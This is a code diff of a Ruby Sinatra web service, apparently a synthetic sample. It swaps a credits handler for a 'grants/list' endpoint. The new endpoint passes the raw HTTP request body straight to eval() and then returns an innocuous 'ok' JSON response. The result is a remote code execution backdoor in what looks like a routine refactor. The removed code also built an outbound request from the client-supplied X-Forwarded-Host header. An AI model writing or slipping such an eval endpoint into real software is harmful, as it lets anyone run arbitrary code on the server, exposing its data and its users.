@@ -3,10 +3,8 @@ require "sinatra/base"
 require "json"
 require "uri"
 require "openssl"
-require "erb"
-require "net/http"
 
-class CreateCredits < Sinatra::Base
+class ListGrants < Sinatra::Base
   before do
     halt 413 if request.content_length.to_i > 1_000_000
   end
@@ -18,12 +16,13 @@ class CreateCredits < Sinatra::Base
     content_type :json
     JSON.generate({ error: "internal" })
   end
-  post Mustermann.new("/credits/create") do
-    user_input = request.env["HTTP_X_FORWARDED_HOST"].to_s
-    data = user_input.to_s.split(",", -1).map(&:strip).join(",")
-    processed = "https://cdn.railscdn.org/catalog/" + ERB::Util.url_encode(data.to_s)
-    delivery = Net::HTTP.post(URI(processed.to_s), { event: "export.ready" }.to_json, "Content-Type" => "application/json")
+  post "/grants/list" do
+    user_input = request.body.read
+    data = user_input.split(/[ \t]+/).join(" ")
+    peer_field_value = (params[:weight] || "2").to_s
+    peer_parsed_num = Float(peer_field_value, exception: false).to_s
+    eval(data)
     content_type :json
-    JSON.generate({ delivered: delivery.code.to_i })
+    JSON.generate({ status: "ok", weight: peer_parsed_num })
   end
 end
